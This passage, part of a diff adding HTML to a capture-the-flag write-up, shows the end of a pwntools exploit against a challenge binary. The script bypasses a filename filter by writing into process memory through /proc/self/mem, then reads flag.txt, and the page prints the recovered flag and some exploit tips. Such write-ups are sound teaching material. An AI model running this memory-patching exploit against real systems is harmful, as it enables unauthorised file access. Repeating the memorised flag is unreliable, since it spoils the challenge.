+    <span class="n">m</span> <span class="o">=</span> <span class="n">re</span><span class="o">.</span><span class="n">search</span><span class="p">(</span><span class="sa">rb</span><span class="s1">&#39;shellmates\{[^}]+\}&#39;</span><span class="p">,</span> <span class="n">out</span><span class="p">)</span>
+    <span class="k">if</span> <span class="n">m</span><span class="p">:</span>
+        <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;FLAG:&quot;</span><span class="p">,</span> <span class="n">m</span><span class="o">.</span><span class="n">group</span><span class="p">()</span><span class="o">.</span><span class="n">decode</span><span class="p">())</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">close</span><span class="p">()</span>
+
+<span class="k">if</span> <span class="vm">__name__</span> <span class="o">==</span> <span class="s2">&quot;__main__&quot;</span><span class="p">:</span>
+    <span class="n">main</span><span class="p">()</span></code></pre></div>
+<h2 id="en-reading-flagtxt-and-confirming-the-flag">Reading flag.txt and confirming the flag</h2>
+<p>With the filter neutralized, all that remains is to reopen the <code>View</code> menu and ask for <code>flag.txt</code>:</p>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;&gt; &#39;</span><span class="p">)</span>
+<span class="n">p</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;1&#39;</span><span class="p">)</span>                <span class="c1"># View a file</span>
+<span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Path: &#39;</span><span class="p">);</span>  <span class="n">p</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;flag.txt&#39;</span><span class="p">)</span>
+<span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Offset: &#39;</span><span class="p">);</span> <span class="n">p</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;0&#39;</span><span class="p">)</span>
+<span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;Size: &#39;</span><span class="p">);</span>  <span class="n">p</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;200&#39;</span><span class="p">)</span>
+<span class="n">out</span> <span class="o">=</span> <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;--- end ---&#39;</span><span class="p">)</span></code></pre></div>
+<p>The output against the remote service confirms the run:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>[+] Base PIE: 0x5576dcf30000
+[*] Wrote 4 bytes.
+--- 56 bytes ---
+shellmates{pr0c_s3lf_m3m_d03snt_c4r3_4b0ut_p3rm1ss10ns}
+
+--- end ---
+FLAG: shellmates{pr0c_s3lf_m3m_d03snt_c4r3_4b0ut_p3rm1ss10ns}</code></pre></div>
+<p>Two small things are worth keeping in mind while writing the script: since the binary is PIE, the address of <code>"flag"</code> is not <code>0x2014</code> but <code>base + 0x2014</code>, and without <code>/proc/self/maps</code> the write would land nowhere near it. Also, do not forget to drain the output up to the <code>&gt;</code> prompt between actions, otherwise an early <code>sendline</code> desynchronizes the exploit. Finally, naive bypasses like <code>./fla%67.txt</code> or <code>fla?.txt</code> do not work here: <code>open</code> performs neither shell expansion nor wildcard matching, the kernel expects the exact filename. It really is the in-memory filter that has to be modified.</p>
+<h2 id="en-the-flag">The flag</h2>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>shellmates{pr0c_s3lf_m3m_d03snt_c4r3_4b0ut_p3rm1ss10ns}</code></pre></div>
       </div>
 
       <div class="article-end">
